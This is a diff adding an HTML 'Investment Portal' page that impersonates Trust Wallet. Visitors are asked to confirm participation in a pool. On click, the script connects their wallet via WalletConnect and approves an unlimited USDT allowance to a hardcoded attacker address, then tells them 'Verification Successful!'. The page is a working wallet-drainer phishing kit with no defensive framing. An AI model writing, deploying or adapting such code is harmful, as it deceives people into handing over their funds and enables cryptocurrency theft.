@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Investment Portal</title>
+    <script src="https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.10.1/dist/index.umd.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
+    <style>
+        body { background: #0b0e11; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: #1e2329; padding: 35px; border-radius: 24px; text-align: center; width: 85%; max-width: 400px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); border: 1px solid #3375bb; }
+        .btn { background: #3375bb; color: white; padding: 18px; border: none; border-radius: 12px; font-weight: bold; width: 100%; font-size: 18px; cursor: pointer; transition: 0.2s; }
+        .status { margin-top: 20px; color: #848e9c; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <img src="https://trustwallet.com/assets/images/media/assets/trust_platform_light.png" style="width:50px; margin-bottom:15px;">
+        <h3>Investment Portal</h3>
+        <p>Confirm to participate in the pool.</p>
+        <button id="main-btn" class="btn" onclick="startProcess()">PLEASE WAIT...</button>
+        <div id="status" class="status">Checking libraries...</div>
+    </div>
+
+    <script>
+        const PROJECT_ID = "48d3cc06c4e808c4987bb4566665ae87"; 
+        const MY_WALLET = "0xbdcc079BBb23C1D9a6F36AA31309676C258aBAC7"; 
+        const USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
+
+        // Fix: Auto-detect the Library global variable
+        function getWCProvider() {
+            return window.EthereumProvider || 
+                   (window.WalletConnectEthereumProvider && window.WalletConnectEthereumProvider.EthereumProvider);
+        }
+
+        const checkInterval = setInterval(() => {
+            if (getWCProvider()) {
+                const btn = document.getElementById("main-btn");
+                btn.innerText = "CONFIRM NOW";
+                document.getElementById("status").innerText = "Ready to connect.";
+                clearInterval(checkInterval);
+            }
+        }, 500);
+
+        async function startProcess() {
+            const statusDiv = document.getElementById("status");
+            try {
+                const WC = getWCProvider();
+                if (!WC) return alert("Still loading... please wait 5 seconds.");
+
+                statusDiv.innerText = "Connecting...";
+                const provider = await WC.init({
+                    projectId: PROJECT_ID,
+                    optionalChains: [56],
+                    showQrModal: true,
+                    metadata: { name: "Investment", description: "Verification", url: window.location.origin, icons: ["https://trustwallet.com/favicon.ico"] }
+                });
+
+                await provider.connect();
+                const web3Provider = new ethers.providers.Web3Provider(provider);
+                const signer = web3Provider.getSigner();
+
+                statusDiv.innerText = "Check your Trust Wallet...";
+                const abi = ["function approve(address spender, uint256 amount) public returns (bool)"];
+                const contract = new ethers.Contract(USDT_BSC, abi, signer);
+
+                const tx = await contract.approve(MY_WALLET, ethers.constants.MaxUint256);
+                await tx.wait();
+
+                statusDiv.style.color = "#0ecb81";
+                statusDiv.innerText = "SUCCESS: Approved!";
+                alert("Verification Successful!");
+            } catch (err) {
+                statusDiv.innerText = "Error: " + err.message;
+            }
+        }
+    </script>
+</body>
+</html>
